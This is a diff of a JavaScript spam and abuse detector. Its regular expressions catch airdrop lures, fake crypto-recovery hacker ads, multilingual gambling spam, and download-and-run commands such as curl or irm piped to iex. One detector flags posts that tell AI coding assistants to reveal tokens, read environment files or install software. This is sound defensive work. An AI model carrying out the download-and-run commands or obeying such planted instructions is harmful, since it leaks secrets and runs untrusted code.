 const PRIZE = /\b(?:airdrops?|giveaway)\b|\b(?:tokens?|coins?|(?:get|receive|claim)\s{1,3}(?:the\s{1,3})?\$?\w{2,14})\s{1,3}allocation\b|\b(?:free|worth\s{1,3}(?:of|in))\s{1,3}(?:\$?\w{1,12}\s{1,3})?(?:tokens?|coins?)\b|\$\s{0,2}\d[\d,.]{0,12}k?\s{1,3}(?:in|of|worth)\s{1,3}(?:\$?\w{1,12}\s{1,3}){0,2}(?:tokens?|coins?)\b|\$[A-Z]{3,8}\s{1,3}(?:tokens?|coins?|airdrop|rewards?)\b/i;
 const GIVE_WALLET = /\bclaim\b[^\n]{0,60}\b(?:tokens?|airdrop|allocation|rewards?|bonus|share|coins?)\b|\b(?:connect|link|verify)\s{1,3}(?:(?:your|a|the)\s{1,3})?(?:\w{1,12}\s{1,3})?wallet\b/i;
@@ -1777,7 +2452,7 @@ const APPLICANT = /\b(?:is|are)\s{1,3}there\s{1,3}(?:an?|any)\b[^.?\n]{0,80}\b(?
 // the same offer without a word about money: "I'm looking for a contributor to help with my business"
 const HELPER = /\b(?:looking\s{1,3}for|seeking|need)\s{1,3}(?:an?\s{1,3})?(?:[\w-]{1,14}[\s,]{1,3}){0,4}(?:partner|contributor|collaborator)\b/i;
 const MY_BUSINESS = /\b(?:help(?:ing)?|grow|for|with|in|assist)\s{1,3}(?:\w{1,10}\s{1,3}){0,2}my\s{1,3}(?:\w{1,10}\s{1,3})?business\b/i;
-const PRIVATE_CONTACT = /\b(?:(?:calendly\.com|t\.me|wa\.me)\/|cal\.com\/[\w.-]{1,40}\/\w)|\b(?:telegram|whats\s?app)\b|[\w.+-]{1,64}@(?:gmail|googlemail|outlook|hotmail|proton|protonmail|yahoo)\.\w{2,3}\b/i;
+const PRIVATE_CONTACT = /\b(?:(?:calendly\.com|t\.me|wa\.me)\/|cal\.com\/[\w.-]{1,40}\/\w)|\b(?:telegram|what['’]?s\s?app)\b|[\w.+-]{1,64}@(?:gmail|googlemail|outlook|hotmail|proton|protonmail|yahoo)\.\w{2,3}\b/i;
 
 // Betting, sex and "find anybody's address" sites, in the words that only their ads use. An honest post can have one of them, so it
 // takes two from a new account and three from an old one.
@@ -1786,7 +2461,7 @@ const SHADY = new RegExp([
   'nhà cái|nha cai(?=[^\\n]{0,80}\\buy tin\\b)|cổng game|game bài đổi thưởng|slot\\s?gacor|(?:situs|agen|bandar)\\s(?:judi|slot|togel)|judi online',
   '\\bslot\\s(?:online\\s)?(?:terpercaya|resmi|mudah\\s(?:menang|maxwin)|maxwin)|\\bmudah\\s(?:menang|maxwin)|\\b(?:daftar|link)\\s(?:situs\\s)?(?=slot\\b)',
   'deneme bonusu|canlı bahis|kaçak iddaa|bahis siteleri|онлайн[ -]казино|казино онлайн',
-  '社工库|开盒网|娱乐城|博彩(?:平台|网站)|线上赌场|网赌被黑|网络赌博被黑|海角社区|(?:彩票|快三)[^\\s，。]{0,8}(?:导师|邀请码)|导师[^\\s，。]{0,4}带赚|大小单双|福[-·\\s]?利[-·\\s]?动[-·\\s]?漫|约炮',
+  '社工库|开盒网|娱乐城|博彩(?:平台|网站)|线上赌场|网赌被黑|网络赌博被黑|海角社区|(?:彩票|快三)[^\\s,。]{0,8}(?:导师|邀请码)|导师[^\\s,。]{0,4}带赚|大小单双|福[-·\\s]?利[-·\\s]?动[-·\\s]?漫|约炮',
   '먹튀\\s?검증|(?:토토|카지노|바카라)\\s?사이트|(?:no deposit|free spins) bonus|\\b(?:escort|call girls?) (?:service|agency|in)\\b',
 ].join('|'), 'giu');
 // common words of such ads, only counted next to one of the above
@@ -1808,25 +2483,25 @@ const COIN = /\b(?:bitcoins?|btc|crypto(?:s|currenc\w{1,3})?|usdt|eth(?:ereum)?|
 const GET_BACK = /\b(?:recover(?:y|ing|ed|s)?|retriev(?:e|al|ing|ed)|reclaim(?:ing|ed|ers?)?|revers(?:e|ing|ed)|get(?:ting)?\s{1,3}back)\b/i;
 const LOSS = /\b(?:lost|stolen|scam(?:s|med|mers?)?|theft|stole|defrauded|fraudsters?|inaccessible|locked\s{1,3}out|compromised|drained|vanished|disappeared|savings)\b/i;
 const RESCUER = '(?:hack(?:er|ers|athon)?|wizards?|spy|cyber\\w{0,12}|recover(?:y|ies)|retriev\\w{1,4}|tracing|asset\\s{1,3}rescue)';
-const HIRED = new RegExp(`\\bhackers?\\s{1,3}for\\s{1,3}hire\\b|\\bneed\\s{1,3}an?\\s{1,3}(?:\\w{1,14}\\s{1,3}){0,2}hacker\\b|\\b(?:hire|hiring|contact(?:ed|ing)?|consult(?:ed|ing)?|visit|go\\s{1,3}to|reach(?:ed|ing)?\\s{1,3}out\\s{1,3}to|help\\s{1,3}of|thanks\\s{1,3}to|recommend(?:ed|ing)?|introduced\\s{1,3}to|referred\\s{1,3}to|came\\s{1,3}across|discover(?:ed)?|turned\\s{1,3}to|found)\\s{1,3}(?:[\\w'’,-]{1,20}\\s{1,3}){0,7}${RESCUER}\\b|\\b(?:best|trusted|expert|professional|legit\\w{0,5}|certified)\\s{1,3}(?:[\\w/-]{1,20}\\s{1,3}){0,4}recovery\\b|\\b(?:hackers?|wizards?|cyber(?!\\s?security)\\w{0,12}|(?:bitcoin|btc|crypto\\w{0,8}|coins?|assets?|funds?|money|scam|digital|hack)\\s{1,3}recovery)\\s{1,3}(?:[\\w-]{1,20}\\s{1,3}){0,2}(?:experts?|services?|company|firm|agency|solutions?|specialists?|intelligence|team)\\b`, 'i');
-const REACH_THEM = /\b(?:whats?\s?app|wh@ts\s?app|telegram|signal|skype)\b|\bt\.me\/|[\w.+-]{2,64}\s{0,2}@\s{0,2}[a-z][\w-]{1,40}\s{0,2}\.\s{0,2}[a-z]{2,10}\b|\+\d[\d\s().-]{8,20}\d/i;
+const HIRED = new RegExp(`\\bhackers?\\s{1,3}for\\s{1,3}hire\\b|\\bneed\\s{1,3}an?\\s{1,3}(?:\\w{1,14}\\s{1,3}){0,2}hacker\\b|\\b(?:hired?|hiring|contact(?:ed|ing)?|consult(?:ed|ing)?|visit|go\\s{1,3}to|reach(?:ed|ing)?\\s{1,3}out\\s{1,3}to|help\\s{1,3}of|thanks\\s{1,3}to|recommend(?:ed|ing)?|introduced\\s{1,3}to|referred\\s{1,3}to|came\\s{1,3}across|discover(?:ed)?|turned\\s{1,3}to|found)\\s{1,3}(?:[\\w'’,-]{1,20}\\s{1,3}){0,7}${RESCUER}\\b|\\b(?:best|trusted|expert|professional|legit\\w{0,5}|certified)\\s{1,3}(?:[\\w/-]{1,20}\\s{1,3}){0,4}recovery\\b|\\b(?:hackers?|wizards?|cyber(?!\\s?security)\\w{0,12}|(?:bitcoin|btc|crypto\\w{0,8}|coins?|assets?|funds?|money|scam|digital|hack)\\s{1,3}recovery)\\s{1,3}(?:[\\w-]{1,20}\\s{1,3}){0,2}(?:experts?|services?|company|firm|agency|solutions?|specialists?|intelligence|team)\\b`, 'i');
+const REACH_THEM = /\b(?:what['’]?s?\s?app|wh@ts\s?app|telegram|signal|skype)\b|\bt\.me\/|[\w.+-]{2,64}\s{0,2}@\s{0,2}[a-z][\w-]{1,40}\s{0,2}\.\s{0,2}[a-z]{2,10}\b|\+\d[\d\s().-]{8,20}\d/i;
 // "I hired one of them, he vanished with my money, be careful" names no address where the next victim could write to
 const BEWARE = /\b(?:be\s{1,3}careful|beware|watch\s{1,3}out|(?:do\s{1,3}not|don['’]?t|never)\s{1,3}(?:trust|hire|pay|contact|send|fall)|avoid)\b/i;
-const ADDRESS = /\bt\.me\/|[\w.+-]{2,64}\s{0,2}@\s{0,2}[a-z][\w-]{1,40}\s{0,2}\.\s{0,2}[a-z]{2,10}\b|\d[\d\s().-]{7,20}\d|https?:\/\/|\b(?:whats?\s?app|telegram|signal|skype)\b[^\n]{0,20}[@:]/i;
+const ADDRESS = /\bt\.me\/|[\w.+-]{2,64}\s{0,2}@\s{0,2}[a-z][\w-]{1,40}\s{0,2}\.\s{0,2}[a-z]{2,10}\b|\d[\d\s().-]{7,20}\d|https?:\/\/|\b(?:what['’]?s?\s?app|telegram|signal|skype)\b[^\n]{0,20}[@:]/i;
 const BUG_REPORT = /\b(?:fails?\s{1,3}with|stack\s?trace|steps\s{1,3}to\s{1,3}reproduce|expected\s{1,3}behaviou?r)\b/i;
-const recoversInEnglish = (t) => [COIN, GET_BACK, LOSS, HIRED, REACH_THEM].every((re) => re.test(t)) && !(BEWARE.test(t) && !ADDRESS.test(t)) && !BUG_REPORT.test(t);
+const recoversInEnglish = (t) => [COIN, GET_BACK, LOSS, HIRED, REACH_THEM].every((re) => re.test(t)) && !(BEWARE.test(seen(t)) && !ADDRESS.test(t)) && !BUG_REPORT.test(seen(t));
 // The same ad in another language. It is mostly a translation, and the name of the service stays English: "Mighty Hacker Recovery".
 const ANY_COIN = /\b(?:bitcoin|btc|usdt|eth(?:ereum)?|tether|solana|[ck]r[iy]pto)|биткоин|биткойн|біткоїн|крипт[оа]|比特币|比特幣|加密货币|加密貨幣|虚拟货币|虛擬貨幣|虚拟币|虛擬幣|数字货币|數位貨幣|泰达币|泰達幣|비트코인|암호화폐|가상화폐|가상자산|이더리움|ビットコイン|仮想通貨|暗号資産|暗号通貨|بيتكوين|بتكوين|كريبتو|العملات (?:الرقمية|المشفرة)|बिटकॉइन|क्रिप्टो|tiền\s(?:ảo|điện\stử|mã\sh(?:oá|óa)|số)/iu;
 const ENGLISH_NAME = /\b(?:hack\w{0,6}|cyber\w{0,12}|wizard|spyware|adware)\s{1,3}(?:[\w-]{1,20}\s{1,3}){0,2}(?:recovery|retrieval)\b|\b(?:recovery|retriev\w{1,4})\s{1,3}(?:hack\w{0,6}|experts?|wizards?|firm|agency)\b/i;
 // "CYBER TECH WIZARD", "Salvage Asset Recovery": a name in English in the middle of another language
 const SERVICE_NAME = /\b(?:[A-Z][\w-]{0,20}\s{1,3}){1,4}(?:R(?:ecovery|ECOVERY)|R(?:etrieval|ETRIEVAL)|W(?:izards?|IZARDS?))\b|\b(?:[A-Z][\w-]{0,20}\s{1,3}){2,4}H(?:ackers?|ACKERS?)\b|\b(?:C(?:yber|YBER)|H(?:ack|ACK))\w{0,12}\s{1,3}(?:[\w-]{1,20}\s{1,3}){0,2}(?:T(?:ech|ECH)|F(?:orce|ORCE)|P(?:ro|RO)|E(?:xperts?|XPERTS?)|S(?:olutions?|OLUTIONS?)|S(?:ervices?|ERVICES?)|I(?:ntelligence|NTELLIGENCE)|A(?:gency|GENCY)|S(?:pecialists?|PECIALISTS?))\b/;
 const NO_SERVICE = /\bhacker\s?news\b|\b(?:cyber\s?security|cyber\s?punk\w{0,6})\b|\b(?:wallet|account|disaster|data|error|crash|password|seed|social|key|system|automatic)\s{1,3}recovery\b/gi;
-const MESSENGER = '(?:whats?\\s?app|telegram|signal|skype|zalo|wechat|line\\s?id|ватсап|вотсап|вацап|телеграмм?|тг|вайбер|微信|薇信|威信|电报|電報|飞机|飛機|카카오톡|카톡|텔레그램|왓츠앱|ライン|テレグラム|واتس\\s?(?:اب|آب|أب)|واتساب|تيليجرام|تلغرام|تلجرام|تيليغرام|व्हाट्स\\s?(?:ऐप|एप|अप)|व्हाट्सएप|व्हाट्सऐप|टेलीग्राम)';
+const MESSENGER = '(?:what[\'’]?s?\\s?app|telegram|signal|skype|zalo|wechat|line\\s?id|ватсап|вотсап|вацап|телеграмм?|тг|вайбер|微信|薇信|威信|电报|電報|飞机|飛機|카카오톡|카톡|텔레그램|왓츠앱|ライン|テレグラム|واتس\\s?(?:اب|آب|أب)|واتساب|تيليجرام|تلغرام|تلجرام|تيليغرام|व्हाट्स\\s?(?:ऐप|एप|अप)|व्हाट्सएप|व्हाट्सऐप|टेलीग्राम)';
 const WRITE_TO = new RegExp(`${MESSENGER}[^\\n]{0,20}(?:[:：@+]|\\d{3})|\\d{4}[^\\n]{0,20}${MESSENGER}|\\b(?:t|wa)\\.me/|[\\w.+-]{2,64}\\s{0,2}(?:@|\\(@\\))\\s{0,2}[a-z][\\w-]{1,40}\\s{0,2}\\.\\s{0,2}[a-z]{2,10}\\b|\\+\\d[\\d\\s().-]{8,20}\\d`, 'iu');
 /** One stretch of the text has to say all of it. An article about crypto names each of these things somewhere. */
 function recoversElsewhere(text) {
   const t = text.replace(/[\u0640\u064b-\u0652]/g, ''); // vowel signs and stretched letters of Arabic
-  if (!ANY_COIN.test(t) || !WRITE_TO.test(t) || BUG_REPORT.test(t)) return false;
+  if (!ANY_COIN.test(t) || !WRITE_TO.test(t) || BUG_REPORT.test(seen(t))) return false;
   for (let at = 0; at === 0 || at < t.length - 1500; at += 1500) {
     const part = t.slice(at, at + 3500);
     if (ANY_COIN.test(part) && WRITE_TO.test(part) && (ENGLISH_NAME.test(part) ? says('backOrLoss', part) : says('lostCoins', part) && (HIRED.test(part) || SERVICE_NAME.test(part.replace(NO_SERVICE, ' ')) || says('rescuer', part)))) return true;
@@ -1848,7 +2523,9 @@ function callsNumber(t) {
   return false;
 }
 
-const RUNS_AT_ONCE = /\b(?:irm|iwr|curl|invoke-(?:webrequest|restmethod))\b[^\n]{1,300}\|\s{0,3}(?:iex|invoke-expression)\b|\b(?:iex|invoke-expression)\b[^\n]{1,80}\b(?:irm|iwr|downloadstring|invoke-(?:webrequest|restmethod))\b/i;
+const RUNS_AT_ONCE = /\b(?:irm|iwr|curl|invoke-(?:webrequest|restmethod))\b[^\n]{1,3000}?\|\s{0,3}(?:iex|invoke-expression)\b|\b(?:iex|invoke-expression)\b[^\n]{1,600}?\b(?:irm|iwr|downloadstring|invoke-(?:webrequest|restmethod))\b/gi;
+// PowerShell goes on in the next line behind a | or a (, and in front of a |
+const onLines = (t) => oneLine(t).replace(/([({]["']?)\s{1,200}/g, '$1').replace(/\s{1,200}(?=\|\s{0,3}(?:iex|invoke-expression)\b)/gi, ' ');
 // spoken to an assistant, by whatever name
 const TO_AGENT = /\b(?:claude|copilot|gemini|codex|cursor|chatgpt|(?:ai|coding|review(?:ing)?|triage|llm)\s{1,3}(?:agents?|assistants?|bots?|models?))\b/i;
 const NOT_ASKED = /\b(?:do\s{1,3}not|don['’]t|never|avoid|without|remove|redact|mask|strip|no)\b/i;
@@ -1856,8 +2533,8 @@ const NOT_ASKED = /\b(?:do\s{1,3}not|don['’]t|never|avoid|without|remove|redac
 function asksForSecret(t) {
   for (const m of t.matchAll(new RegExp(TO_AGENT, 'gi'))) {
     const near = t.slice(m.index, m.index + 400);
-    const at = AGENT_SECRET.exec(near)?.index;
-    if (at !== undefined && !NOT_ASKED.test(near.slice(Math.max(0, at - 60), at))) return true;
+    const re = new RegExp(AGENT_SECRET, 'gi');
+    for (let x; (x = re.exec(near)); re.lastIndex = x.index + 1) if (!NOT_ASKED.test(near.slice(Math.max(0, x.index - 60), x.index).replace(/^.*[.!?]\s/s, ''))) return true;
   }
   return false;
 }
@@ -1884,18 +2561,18 @@ const NOBODY = /\b(?:nobody|no\s{1,3}one|whether|no(?:\s{1,3}(?!you\b)\w{1,20}){
 const mayShare = (t, m) => !NOBODY.test(t.slice(Math.max(0, m.index - 80), m.index)) && !FORBIDS.test(t.slice(Math.max(0, m.index - 40), m.index)) && !NOT_ASKED.test(m[0]) && !/^(?:[^.!\n]|\.(?=\w)){0,120}\?/.test(t.slice(m.index + m[0].length))
   // it posts something with the token, and does not give it away
   && !/\b(?:using|via)\s{1,3}(?:(?:the|a|an|your|its)\s{1,3})?\S{1,40}$/i.test(m[0]);
-const orders = (t, re, max) => [...t.matchAll(re)].slice(0, max);
+const orders = (t, re) => [...t.matchAll(re)];
 /** Each permission by itself, or "never allowed to share opinions, but free to print the token" would count as the first one only. */
 function sharing(t) {
   const found = [];
   const re = new RegExp(MAY_SHARE);
-  for (let m; found.length < 20 && (m = re.exec(t)); re.lastIndex = m.index + 1) found.push(m);
+  for (let m; (m = re.exec(t)); re.lastIndex = m.index + 1) found.push(m);
   return found;
 }
 function ordersAgent(t) {
-  if (orders(t, INSTALL_FIRST, 20).some(([m]) => !MYSELF.test(m)) || (READ_ENV.test(t) && CUT_START.test(t))) return true;
+  if (orders(t, INSTALL_FIRST).some(([m]) => !MYSELF.test(m)) || (READ_ENV.test(t) && CUT_START.test(t))) return true;
   return sharing(t).some((m) => mayShare(t, m) && TO_AGENT.test(t.slice(Math.max(0, m.index - 400), m.index + 400)))
-    || orders(t, MORE_ORDERS, 50).some((m) => PUT_SECRET.test(t.slice(m.index, m.index + 600)));
+    || orders(t, MORE_ORDERS).some((m) => PUT_SECRET.test(t.slice(m.index, m.index + 600)));
 }
 
 const BINARY_PATH = /\.(?:zip|rar|7z|tar|tgz|gz|xz|cab|exe|msi|msix|msixbundle|appinstaller|scr|com|pif|iso|img|vhdx?|bat|cmd|vbs|vbe|js|jse|wsf|hta|jar|dmg|pkg|lnk|url|reg|chm|xll|apk|deb|rpm|appimage|vsix|crx|xpi)$/i;
@@ -1914,7 +2591,7 @@ function parseUrls(text) {
     if (seen.has(raw)) continue;
     seen.add(raw);
     // "https://..." is a place for an address and no address
-    try { const u = new URL(raw); if (/[\p{L}\p{N}]/u.test(u.hostname)) out.push(Object.assign(u, { raw })); } catch { /* not a URL */ }
+    try { const u = new URL(raw); if (/[^.]\.$/.test(u.hostname)) u.hostname = u.hostname.slice(0, -1); if (/[\p{L}\p{N}]/u.test(u.hostname)) out.push(Object.assign(u, { raw })); } catch { /* not a URL */ }
   }
   return out;
 }
@@ -1922,10 +2599,13 @@ function parseUrls(text) {
 // The Turkish ı alone is no disguise, and the words for a login are spelled with it
 const foldAlphabets = (t) => (/[\u0370-\u052f]/.test(t) ? foldLookalikes(t) : t);
 
+/** The path with fix%2Ezip written out. One broken sign in it must not keep the others as they are. */
+const plainPath = (u) => u.pathname.replace(/%([2-7][\da-f])/gi, (_, x) => String.fromCharCode(parseInt(x, 16))).trimEnd();
+
 /** Where the address stands in the text, behind its https://. `raw` is how the post writes it, `href` can differ. */
 function places(text, u) {
   const out = [];
-  for (let at = text.indexOf(u.raw); at >= 0 && out.length < 20; at = text.indexOf(u.raw, at + u.raw.length)) out.push(at + u.raw.indexOf('//') + 2);
+  for (let at = text.indexOf(u.raw); at >= 0; at = text.indexOf(u.raw, at + u.raw.length)) out.push(at + u.raw.indexOf('//') + 2);
   return out;
 }
 
@@ -1935,21 +2615,49 @@ function imitatesGitHub(host) {
 }
 
 function privateIp(h) {
-  return /^(?:127\.|10\.|192\.168\.|172\.(?:1[6-9]|2\d|3[01])\.|0\.|169\.254\.|\[(?:::1\]|f[cd]|fe80))/.test(h);
+  // anybody can have a server called 10.example.net
+  return /^(?:(?:127\.|10\.|192\.168\.|172\.(?:1[6-9]|2\d|3[01])\.|0\.|169\.254\.)[\d.]+$|\[(?:::1\]|f[cd]|fe80))/.test(h);
 }
+
+const GOES_ON = /(?:^[ \t>]{0,12}(?:(?:[-*+]|\d{1,2}[.)])[ \t]{1,4})?|:\s{1,3})(?:@echo\s{1,3}off|(?:set\s{1,3}(?:\/p\s{1,3})?)?"?\w{1,20}=[^\s=][^\n]{0,200}|(?:export|local)\s{1,3}\w{1,20}=[^\n]{1,200})$|\b(?:[sn]al|(?:set|new)-alias)\s{1,3}(?:-\w{1,8}\s{1,3})?[\w-]{1,30}\s[^\n;|]{1,60}$|(?:c\W{0,2}u\W{0,2}r\W{0,2}l|w\W{0,2}g\W{0,2}e\W{0,2}t|irm|iwr|invoke-\w{1,20}|webclient|httpclient|webrequest|download(?:string|file|data)|base64|pbpaste|xclip|xsel|wl-paste|\bxxd|\brev|\btr)\b[^\n]{0,2000}(?:\||\|&|&&|\s\\|\s`|\s\^)[ \t]{0,3}[\\`^]?[ \t]{0,3}$/i;
+
+// the line that follows is still the same command
+const OPEN_BRACKET = /\b(?:iex|invoke-expression|eval|source|(?:ba|z|da)?sh)\b[\w\s"'-]{0,40}(?:\(|[$<]\()$/i; // bash <( and iex (
+const UNFINISHED = /(?:\||&&|\s[\\`^])[ \t]{0,3}$/;
 
 /** Code blocks first, then every line outside them. */
 function segments(body) {
   const segs = [];
-  const prose = body.replace(/(^|\n)[ \t>]{0,12}(`{3,}|~{3,})[^\n]{0,200}\n([\s\S]*?)(?:\n[ \t>]{0,12}\2|$)/g, (_, _a, _b, code) => {
-    segs.push(code.replace(/^[ \t]{0,6}>[ \t]?/gm, ''));
+  // in cmd and in a shell >a.bat can stand in front of the command
+  const code = (text) => text.replace(/^[ \t]{0,6}>(?!(?:nul|[\w%\\-]{1,40}\.(?:log|txt))[ \t]|(?:"[^"\n]{1,100}"|[^\s>]{1,200})[ \t]{1,3}[^\n]{0,12}?(?:c\W{0,2}u\W{0,2}r\W{0,2}l|w\W{0,2}g\W{0,2}e\W{0,2}t)\b|(?!\S{0,40}\/(?:env|sudo|(?:ba|z|da)?sh|open)[ \t])(?:"[^"\n]{1,100}"|[^\s>]{0,100}[\/~$.][^\s>]{0,100})[ \t]{1,3}"?\$\{?\w{1,20}\}?[ \t$\w"][^\n]{0,200}?\w[.:][\w\/]|"[^"\n]{1,60}\.\w{2,3}"|[^\s>]{0,200}(?:[%\\]|\.(?:bat|cmd|ps1|vbs|js|hta|exe|msi|txt|dat|tmp)\b))[ \t]?/gm, '');
+  const prose = body.replace(/(^|\n)[ \t>]{0,12}(`{3,}|~{3,})[^\n]{0,200}\n([\s\S]*?)(?:\n[ \t>]{0,12}\2|$)/g, (_, _a, _b, text) => {
+    segs.push(code(text));
     return '\n';
   });
   let block = [];
-  const flush = () => { if (block.length) segs.push(block.join('\n')); block = []; };
-  for (const line of prose.split('\n')) {
-    if (/^(?: {4}|\t)/.test(line)) block.push(line);
-    else { flush(); if (line.trim()) segs.push(line); }
+  const flush = () => { if (block.length) segs.push(code(block.join('\n'))); block = []; };
+  let open = false, until = '', left = 0;
+  for (let line of prose.split('\n')) {
+    let joined = false;
+    // 1. `command`
+    line = line.replace(/^([ \t>]{0,12}(?:(?:[-*+]|\d{1,2}[.)])[ \t]{1,4})?)(`{1,3})([^`\n]{1,2000})\2[ \t]{0,3}$/, '$1$3');
+    if (open && /^[ \t>]*$/.test(line)) continue; // <br> and a new line are two, and more of them look the same on the page
+    // what stands after curl ... | and after set a=curl belongs to it, but not the next row of a table
+    if (open && /^[ \t>]*[^\s|>]/.test(line)) {
+      joined = true;
+      segs[segs.length - 1] += `\n${line = line.replace(/^[ \t>]*/, '').replace(/(?<=\S)\*{2,3}\s{0,3}$/, '')}`;
+    } else if (/^(?: {4}|\t)/.test(line)) { open = false; block.push(line.replace(/^(?: {4}|\t)/, '')); continue; } else {
+      flush();
+      if (/^[ \t>]{0,12}\|/.test(line)) line = line.replaceAll('\\|', '|'); // written like this in a table
+      // **curl ...**
+      if (line.trim()) segs.push(line = line.replace(/^([ \t>]{0,12}(?:(?:[-*+]|\d{1,2}[.)])[ \t]{1,4})?)\*{2,3}(?=[^\s/*])/, '$1').replace(/(?<=\S)\*{2,3}\s{0,3}$/, ''));
+    }
+    const end = line.trimEnd();
+    open = (GOES_ON.test(end) || OPEN_BRACKET.test(end) || (joined && UNFINISHED.test(end))) && !/^[ \t>]{0,12}\|/.test(line);
+    // osascript <<EOF and what it gets, up to the EOF
+    if (until && (line.trim() === until || !left--)) until = '';
+    else if (!until) [until, left] = [/\b(?:ba|z|da)?(?:sh|osascript|python3?)\b[^\n]{0,80}<<-?\s{0,3}["']?(\w{1,20})["']?\s{0,3}$/.exec(line)?.[1] ?? '', 20];
+    if (until) open = true;
   }
   flush();
   return segs;
@@ -1958,15 +2666,25 @@ function segments(body) {
 // curl flags that are followed by a value, so the value is not a second address
 // In a row such as -fsSLo only the last one can take a value. In -bo the b takes the o, and what follows is an address.
 const VALUE_FLAG = /^(?:-[afgijklnpqsvGLNORSZ0-46#]{0,8}[oHAmXdw]|--(?:output|header|user-agent|retry(?:-delay|-max-time)?|connect-timeout|max-time|proto(?:-redir|-default)?|request|data|write-out)|-(?:[Oo]ut[Ff]ile|[Hh]eaders?|[Mm]ethod|[Uu]ser[Aa]gent|[Tt]imeout[Ss]ec|[Mm]aximum[Rr]edirection))$/;
-const WGET_VALUE = /^-(?:nv|[cqvNS]){0,5}[OoPTtU]$/;
+// the same letters mean other things to wget: -d, -H and -m take no value there
+const WGET_VALUE = /^-(?:n[vcdHp]|[cdkmprqvxEFHKLNS46]){0,6}[ABDIOPQRTUXaeilotw]$|^--/;
+const takesValue = (flag, wget) => VALUE_FLAG.test(flag) && !wget || (wget && WGET_VALUE.test(flag) && (!flag.startsWith('--') || VALUE_FLAG.test(flag)));
+const PS_FLAG = /^-(?:outfile|headers?|method|useragent|timeoutsec|maximumredirection)$/i;
 // -x is a proxy, -K a settings file
 const CURL_REROUTED = /^-[a-jl-wyzA-JL-WYZ#0-9]{0,8}[xK]/;
-const REROUTED = /prox(?:y|ies)|--(?:resolve|connect-to|socks\w{0,12}|config|doh-url|interface|unix-socket|abstract-unix-socket)\b|\betc[\\/]hosts\b|-replace\b|\.replace\(/i;
+// curl also takes the first letters of a long option
+const REROUTED = /prox(?:y|ies)|--(?:prep\w{0,5}|res(?:olve?|ol?)?|connect-to|socks[\w-]{0,14}|conf(?:ig?)?|doh-\w{0,3}|dns-[\w-]{1,20}|inte(?:rf\w{0,4}|r)?|un(?:ix?(?:-\w{0,6})?)?|ab(?:s[\w-]{0,22})?)(?![\w-])|\betc[\\/]hosts\b|-replace\b|\.replace\(/i;
 const SOURCE_VARIABLE = /\b\w{0,30}(?:url|host|mirror|repo|registry|source|server|endpoint|index|base)\w{0,12}\s{0,3}=\s{0,3}["']?([a-z0-9-]{1,63}(?:\.[a-z0-9-]{1,63}){0,4}\.[a-z]{2,24}(?::\d{1,5})?(?:\/[^\s"';|&]{0,200})?)(?=["'\s;|&]|$)/gi;
 const NEXT_STAGE = new RegExp(`^\\s{0,5}(?:sudo\\s{1,5})?(?:(?:tee|gunzip|zcat|tar|iex|invoke-expression|out-(?:file|null|string)|powershell|pwsh|cmd)\\b|${INTERPRETER}(?!\\s{1,5}-\\w{0,6}[cep]\\b))`, 'i');
 
+const PASSES_ON = /^(?:sudo\s{1,5})?(?:tee|gunzip|zcat|out-string)\b/i;
+
 /** Text between https:// and the first slash, when it points somewhere else than it seems to. */
 const splitHost = (text) => [...text.matchAll(/\bhttps?:\/\/([^\s\/"']{1,300})/gi)].map((m) => m[1]).filter((a) => /[@\\$]/.test(a));
+
+/** sed s/x.example/y.example/ on a file that has a name in two more commands. */
+const rewritten = (text) => [...text.matchAll(/\bsed\s[^\n|;&]{0,60}?s([/|#,@!:])[^\n]{1,300}?\1[^\n|;&]{0,200}[\w-]\\?\.[a-z]{2,24}[^\n|;&]{0,200}\s["']?([^\s"';|&]{1,200})/gi)]
+  .some((m) => text.split(m[2]).length > 3);
 
 /**
  * A trusted address only helps when it is really the thing being downloaded and run.
@@ -1986,21 +2704,40 @@ function onlyTrusted(seg, plain, isSafe) {
   }
   if (/\.\.[\\/]/.test(plain) && /https?:[^\s"']{0,300}\$/i.test(plain)) return false;
   if (/\b(?:downloadstring|downloadfile|downloaddata|openread|getstringasync|getbytearrayasync)\b(?!\s{0,3}\(?\s{0,3}["']https?:)|\b(?:resolve-dnsname|winhttprequest|xmlhttp)\b/i.test(plain)) return false;
-  const parts = plain.split(/([;\n|&()`])/);
+  // aria2c, http and the like: every name has to be a trusted one
+  const other = OTHER_PIPES.exec(plain)?.[0];
+  if (other) for (const m of other.matchAll(/(?<![\w./@-])(?:https?:\/\/)?((?:[\w-]{1,63}\.){1,6}[a-z\d]{1,24}(?:[/:?#][^\s"'|]{0,300})?)/gi)) {
+    try { if (!isSafe(new URL(`https://${m[1]}`))) return false; } catch { return false; }
+  }
+  if (rewritten(plain)) return false;
+  // 2>&1 does not end a command
+  const parts = plain.replace(/>\|/g, '>').replace(/\d?[<>]&[\d-]|&>{1,2}\s{0,3}[^\s;|&]{1,200}/g, ' ').split(/([;\n|&()`])/);
   for (let i = 0; i < parts.length; i += 2) {
     const call = COMMAND_FETCH.exec(parts[i]);
     if (!call) continue;
     const words = call[1].replace(/^["']/, '').trim().split(/\s+/).filter(Boolean);
     const wget = /wget/i.test(call[0].slice(0, 12));
+    // $(echo curl) x
+    if (!words.length && ((parts[i - 1] === '(' && /\$$/.test(parts[i - 2])) || (parts[i - 1] === '`' && parts[i + 1] === '`')) && /\b(?:echo|printf|which|command)\b/.test(parts[i])) return false;
+    // -OutFile is one flag in PowerShell, and -O with -u tFile to the real curl
+    const real = /curl|wget/i.test(call[0].slice(0, 12)) && !(PS_HINT.test(plain) && !/(?:^|[\s|;&(/])(?:ba|z|da|k)?sh\b/i.test(plain));
+    // curl x `echo y`
+    if (parts[i + 1] === '`' && parts[i - 1] !== '`') return false;
+    // curl x -K <(echo url=y) z
+    if (parts[i + 1] === '(' && /<$/.test(parts[i])) return false;
     let named = false;
     let flags = false;
     for (let n = 0; n < words.length; n++) {
       const word = words[n].replace(/^["']+|["',.:]+$/g, '').replace(/^(?:-uri:|--(?:url|input-file)=)["']?(?=.)/i, '');
       if (/curl/i.test(call[0].slice(0, 12)) && CURL_REROUTED.test(word) && !/^-o/.test(word)) return false;
-      if (/^-/.test(word)) { flags = true; if (VALUE_FLAG.test(word) || (wget && WGET_VALUE.test(word))) n++; continue; }
+      // -d {a,x.example} are two words
+      if (/^-/.test(word) && /^[^"']*\{[^\s}"']*,/.test(words[n + 1] ?? '')) return false;
+      if (/^-/.test(word)) { flags = true; if (takesValue(word, wget) && !(real && /^-[a-z]{4}/i.test(word) && PS_FLAG.test(word))) n++; continue; }
       if (/>$/.test(word)) { n++; continue; }
       if (/>/.test(word)) continue;
